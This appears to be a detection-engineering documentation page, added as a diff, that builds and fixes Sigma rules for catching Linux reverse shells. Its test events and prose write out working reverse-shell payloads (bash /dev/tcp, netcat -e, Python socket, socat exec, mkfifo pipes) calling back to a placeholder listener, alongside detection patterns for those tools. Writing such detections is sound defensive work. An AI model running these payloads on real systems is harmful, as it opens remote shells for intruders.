@@ -1,0 +1,195 @@
+---
+icon: target
+title: Reverse shells
+description: Catch bash /dev/tcp, netcat, Python and socat reverse shells, and the network events that catch the ones a command line hides.
+badges: ["process_creation", "network_connection", "T1059.004", "filters"]
+attack: ["T1059.004", "T1059.006"]
+---
+
+> [!TIP] Do this
+> 1. Alert on a shell process opening an outbound connection. It catches every `/dev/tcp` trick whatever the syntax, and shells have almost no other reason to open sockets.
+> 2. Add a process rule for the wrapped forms (`bash -c`, `nc -e`, `python -c`, `socat exec:`) built from what every variant of each payload shares.
+> 3. Exclude container health checks that use `/dev/tcp` in a [filter file](/docs/pipelines/filters) by destination, never by command line.
+
+## Shell redirection leaves no process
+
+A web shell or a command injection bug gives an attacker one command at a time, so the first thing they run is a reverse shell back to a listener such as `nc -lvnp 443` on 203.0.113.10. The classic payload is `bash -i >& /dev/tcp/203.0.113.10/443 0>&1`, and `/dev/tcp` is not a file at all. Bash itself opens the socket when it sees that path in a redirection, which means no process is ever created with `/dev/tcp` in its arguments when someone types the line into an interactive shell.
+
+The process rule only sees the payload when something wraps it, which an exploit nearly always does. A web shell runs `sh -c "bash -c 'bash -i >& /dev/tcp/...'"`, a cron entry runs it through `/bin/sh -c`, and that wrapper's command line is what Sysmon for Linux, auditd `execve` and Elastic Defend record. The network rule further down catches the unwrapped case, so I always deploy the two together.
+
+## The broken process rule
+
+The rule below combines the logic of three SigmaHQ rules: [Suspicious Reverse Shell Command Line](https://github.com/SigmaHQ/sigma/blob/master/rules/linux/builtin/lnx_shell_susp_rev_shells.yml), [Potential Netcat Reverse Shell Execution](https://github.com/SigmaHQ/sigma/blob/master/rules/linux/process_creation/proc_creation_lnx_netcat_reverse_shell.yml) and [Python Reverse Shell Execution Via PTY And Socket Modules](https://github.com/SigmaHQ/sigma/blob/master/rules/linux/process_creation/proc_creation_lnx_python_reverse_shell.yml). Each was written against a known payload, and the test events come from an attacker who varies theirs.
+
+```sigma live targets="splunk,esql,kusto@microsoft_xdr" focus="6-25"
+title: Reverse shell command line
+logsource:
+  product: linux
+  category: process_creation
+detection:
+  selection_devtcp:
+    CommandLine|contains: 'bash -i >& /dev/tcp/'
+  selection_nc_img:
+    Image|endswith:
+      - '/nc'
+      - '/ncat'
+      - '/netcat'
+  selection_nc_flag:
+    CommandLine|contains:
+      - ' -e '
+      - ' -c '
+  selection_python:
+    Image|contains: 'python'
+    CommandLine|contains|all:
+      - ' -c '
+      - 'socket'
+      - 'pty'
+      - 'spawn'
+      - '.connect'
+  condition: selection_devtcp or all of selection_nc_* or selection_python
+level: high
+```
+```json events
+[
+  {"_expect": true, "_note": "A web shell runs the classic bash payload", "Image": "/usr/bin/bash", "ParentImage": "/usr/bin/sh", "User": "www-data", "CommandLine": "bash -c bash -i >& /dev/tcp/203.0.113.10/443 0>&1"},
+  {"_expect": true, "_note": "The same payload without the space after >&", "Image": "/usr/bin/bash", "ParentImage": "/usr/bin/sh", "User": "www-data", "CommandLine": "bash -c bash -i >&/dev/tcp/203.0.113.10/443 0>&1"},
+  {"_expect": true, "_note": "A file descriptor loop with exec, no -i at all", "Image": "/usr/bin/bash", "ParentImage": "/usr/bin/sh", "User": "www-data", "CommandLine": "bash -c exec 5<>/dev/tcp/203.0.113.10/443; cat <&5 | while read line; do $line 2>&5 >&5; done"},
+  {"_expect": true, "_note": "Traditional netcat with -e", "Image": "/usr/bin/nc", "ParentImage": "/usr/bin/sh", "User": "www-data", "CommandLine": "nc -e /bin/sh 203.0.113.10 443"},
+  {"_expect": true, "_note": "Python with os.dup2 and subprocess instead of pty.spawn", "Image": "/usr/bin/python3", "ParentImage": "/usr/bin/sh", "User": "www-data", "CommandLine": "python3 -c import socket,subprocess,os;s=socket.socket();s.connect(('203.0.113.10',443));[os.dup2(s.fileno(),f) for f in (0,1,2)];subprocess.call(['/bin/sh','-i'])"},
+  {"_expect": true, "_note": "socat with a pty, the attacker's favourite for a full terminal", "Image": "/usr/bin/socat", "ParentImage": "/usr/bin/sh", "User": "www-data", "CommandLine": "socat exec:bash -li,pty,stderr,setsid,sigint,sane tcp:203.0.113.10:443"},
+  {"_expect": false, "_note": "A Docker health check tests the database port with /dev/tcp", "Image": "/usr/bin/bash", "ParentImage": "/usr/bin/containerd-shim-runc-v2", "User": "root", "CommandLine": "bash -c </dev/tcp/db.contoso.com/5432"},
+  {"_expect": false, "_note": "An administrator checks a port with netcat", "Image": "/usr/bin/nc", "ParentImage": "/usr/bin/bash", "User": "alice", "CommandLine": "nc -zv db.contoso.com 5432"},
+  {"_expect": false, "_note": "socat forwards a local port, no shell", "Image": "/usr/bin/socat", "ParentImage": "/usr/lib/systemd/systemd", "User": "root", "CommandLine": "socat TCP-LISTEN:8080,fork TCP:10.20.0.15:80"}
+]
+```
+
+Four of the attacker's six commands get through. Before reading on, try to rewrite `selection_devtcp` and `selection_python` around what every variant shares, add socat, and keep the three administrator events quiet.
+
+## The fixed process rule
+
+Every `/dev/tcp` shell needs the path plus a redirection that ties the socket to the shell's input, which is `0>&1`, a `<&` read, or `exec` with a file descriptor. The Docker health check has the path but none of those, so it stays quiet. The Python payloads all import `socket` and call `connect`, then hand the socket to a shell through `pty`, `dup2` or `subprocess`, so the fixed rule requires the first two and any one of the last three. socat only becomes a shell when it runs `exec:` or `system:`.
+
+```sigma live targets="splunk,esql,kusto@microsoft_xdr" focus="7-40"
+title: Reverse shell command line
+id: 4e9a2c71-5b8d-4f36-a0c2-7d1e3b6f9a52
+logsource:
+  product: linux
+  category: process_creation
+detection:
+  selection_devtcp_path:
+    CommandLine|contains:
+      - '/dev/tcp/'
+      - '/dev/udp/'
+  selection_devtcp_io:
+    CommandLine|contains:
+      - '0>&1'
+      - '<&'
+      - 'exec '
+  selection_nc_img:
+    Image|endswith:
+      - '/nc'
+      - '/ncat'
+      - '/netcat'
+      - '/nc.traditional'
+  selection_nc_flag:
+    CommandLine|contains:
+      - ' -e '
+      - ' -c '
+  selection_python_img:
+    Image|contains: 'python'
+  selection_python_socket:
+    CommandLine|contains|all:
+      - 'socket'
+      - 'connect'
+  selection_python_shell:
+    CommandLine|contains:
+      - 'pty'
+      - 'dup2'
+      - 'subprocess'
+  selection_socat_img:
+    Image|endswith: '/socat'
+  selection_socat_exec:
+    CommandLine|contains:
+      - 'exec:'
+      - 'system:'
+  condition: all of selection_devtcp_* or all of selection_nc_* or all of selection_python_* or all of selection_socat_*
+level: high
+```
+```json events
+[
+  {"_expect": true, "_note": "A web shell runs the classic bash payload", "Image": "/usr/bin/bash", "ParentImage": "/usr/bin/sh", "User": "www-data", "CommandLine": "bash -c bash -i >& /dev/tcp/203.0.113.10/443 0>&1"},
+  {"_expect": true, "_note": "The same payload without the space after >&", "Image": "/usr/bin/bash", "ParentImage": "/usr/bin/sh", "User": "www-data", "CommandLine": "bash -c bash -i >&/dev/tcp/203.0.113.10/443 0>&1"},
+  {"_expect": true, "_note": "A file descriptor loop with exec, no -i at all", "Image": "/usr/bin/bash", "ParentImage": "/usr/bin/sh", "User": "www-data", "CommandLine": "bash -c exec 5<>/dev/tcp/203.0.113.10/443; cat <&5 | while read line; do $line 2>&5 >&5; done"},
+  {"_expect": true, "_note": "Traditional netcat with -e", "Image": "/usr/bin/nc", "ParentImage": "/usr/bin/sh", "User": "www-data", "CommandLine": "nc -e /bin/sh 203.0.113.10 443"},
+  {"_expect": true, "_note": "Python with os.dup2 and subprocess instead of pty.spawn", "Image": "/usr/bin/python3", "ParentImage": "/usr/bin/sh", "User": "www-data", "CommandLine": "python3 -c import socket,subprocess,os;s=socket.socket();s.connect(('203.0.113.10',443));[os.dup2(s.fileno(),f) for f in (0,1,2)];subprocess.call(['/bin/sh','-i'])"},
+  {"_expect": true, "_note": "socat with a pty, the attacker's favourite for a full terminal", "Image": "/usr/bin/socat", "ParentImage": "/usr/bin/sh", "User": "www-data", "CommandLine": "socat exec:bash -li,pty,stderr,setsid,sigint,sane tcp:203.0.113.10:443"},
+  {"_expect": false, "_note": "A Docker health check tests the database port with /dev/tcp", "Image": "/usr/bin/bash", "ParentImage": "/usr/bin/containerd-shim-runc-v2", "User": "root", "CommandLine": "bash -c </dev/tcp/db.contoso.com/5432"},
+  {"_expect": false, "_note": "An administrator checks a port with netcat", "Image": "/usr/bin/nc", "ParentImage": "/usr/bin/bash", "User": "alice", "CommandLine": "nc -zv db.contoso.com 5432"},
+  {"_expect": false, "_note": "socat forwards a local port, no shell", "Image": "/usr/bin/socat", "ParentImage": "/usr/lib/systemd/systemd", "User": "root", "CommandLine": "socat TCP-LISTEN:8080,fork TCP:10.20.0.15:80"}
+]
+```
+
+The OpenBSD netcat that Ubuntu ships has no `-e`, so attackers on Ubuntu pipe a named pipe through it instead, as in `mkfifo /tmp/f; nc 203.0.113.10 443 < /tmp/f | sh > /tmp/f`. Neither rule on this page sees that one, because `nc` holds the socket and has no suspicious flag, so pair them with SigmaHQ's [Named Pipe Created Via Mkfifo](https://github.com/SigmaHQ/sigma/blob/master/rules/linux/process_creation/proc_creation_lnx_mkfifo_named_pipe_creation.yml).
+
+## Shells that open sockets
+
+SigmaHQ's [Linux Reverse Shell Indicator](https://github.com/SigmaHQ/sigma/blob/master/rules/linux/network_connection/net_connection_lnx_back_connect_shell_dev.yml) takes the other approach and alerts when bash opens any connection that is not to localhost. It needs no knowledge of the payload, so typed redirections, encoded payloads and future variants all match. I add `ksh`, which supports `/dev/tcp` as well, and `zsh`, whose `ztcp` module opens sockets. `dash`, the `/bin/sh` on Debian and Ubuntu, has no `/dev/tcp`, so it can stay out.
+
+```sigma live targets="splunk,esql,kusto@microsoft_xdr" focus="7-15"
+title: Shell opened a network connection
+id: 7b3d5f08-1c6e-4a92-8e47-0d2c9f5a3b16
+logsource:
+  product: linux
+  category: network_connection
+detection:
+  selection:
+    Image|endswith:
+      - '/bash'
+      - '/ksh'
+      - '/zsh'
+  filter_main_local:
+    DestinationIp:
+      - '127.0.0.1'
+      - '::1'
+  condition: selection and not filter_main_local
+level: high
+```
+```json events
+[
+  {"_expect": true, "_note": "bash connects back to the attacker's listener", "Image": "/usr/bin/bash", "User": "www-data", "DestinationIp": "203.0.113.10", "DestinationPort": 443, "Computer": "web01.contoso.com"},
+  {"_expect": true, "_note": "A payload typed into an existing shell, so no process recorded it", "Image": "/usr/bin/bash", "User": "www-data", "DestinationIp": "203.0.113.10", "DestinationPort": 53, "Computer": "web01.contoso.com"},
+  {"_expect": false, "_note": "A health check opens the database port from inside a container", "Image": "/usr/bin/bash", "User": "root", "DestinationIp": "10.20.0.15", "DestinationPort": 5432, "Computer": "app03.contoso.com"},
+  {"_expect": false, "_note": "curl downloads a package index", "Image": "/usr/bin/curl", "User": "root", "DestinationIp": "198.51.100.40", "DestinationPort": 443, "Computer": "web01.contoso.com"},
+  {"_expect": true, "_note": "An attacker shell connects to the same database host on another port", "Image": "/usr/bin/bash", "User": "www-data", "DestinationIp": "10.20.0.15", "DestinationPort": 4444, "Computer": "app03.contoso.com"}
+]
+```
+```yaml filter focus="8-11"
+title: Database port health checks
+logsource:
+  product: linux
+  category: network_connection
+filter:
+  rules:
+    - 7b3d5f08-1c6e-4a92-8e47-0d2c9f5a3b16 # Shell opened a network connection
+  selection:
+    Image: '/usr/bin/bash'
+    DestinationIp: '10.20.0.15'
+    DestinationPort: 5432
+  condition: not selection
+```
+
+The filter names one destination and one port, so an attacker who gets into the same container and calls home still alerts. I would not filter the health checks by command line here, because a network event carries no command line in Sysmon for Linux, and matching on the process name alone would hide every reverse shell on the host.
+
+## Severity and tuning
+
+I run both rules at high and page on the network rule from internet-facing hosts, because I have never seen an innocent reason for a shell on a web server to talk to an address outside our own ranges. Developer workstations are the exception, since people use `/dev/tcp` for quick port checks, so scope the network rule to servers with a host group in the [filter file](/docs/pipelines/filters) rather than lowering its level.
+
+## References
+
+- [SigmaHQ: Suspicious Reverse Shell Command Line](https://github.com/SigmaHQ/sigma/blob/master/rules/linux/builtin/lnx_shell_susp_rev_shells.yml)
+- [SigmaHQ: Potential Netcat Reverse Shell Execution](https://github.com/SigmaHQ/sigma/blob/master/rules/linux/process_creation/proc_creation_lnx_netcat_reverse_shell.yml)
+- [SigmaHQ: Python Reverse Shell Execution Via PTY And Socket Modules](https://github.com/SigmaHQ/sigma/blob/master/rules/linux/process_creation/proc_creation_lnx_python_reverse_shell.yml)
+- [SigmaHQ: Linux Reverse Shell Indicator](https://github.com/SigmaHQ/sigma/blob/master/rules/linux/network_connection/net_connection_lnx_back_connect_shell_dev.yml)
+- [SigmaHQ: Named Pipe Created Via Mkfifo](https://github.com/SigmaHQ/sigma/blob/master/rules/linux/process_creation/proc_creation_lnx_mkfifo_named_pipe_creation.yml)
+- [GNU Bash manual: Redirections](https://www.gnu.org/software/bash/manual/html_node/Redirections.html)
+- [ATT&CK T1059.004: Unix Shell](https://attack.mitre.org/techniques/T1059/004/)
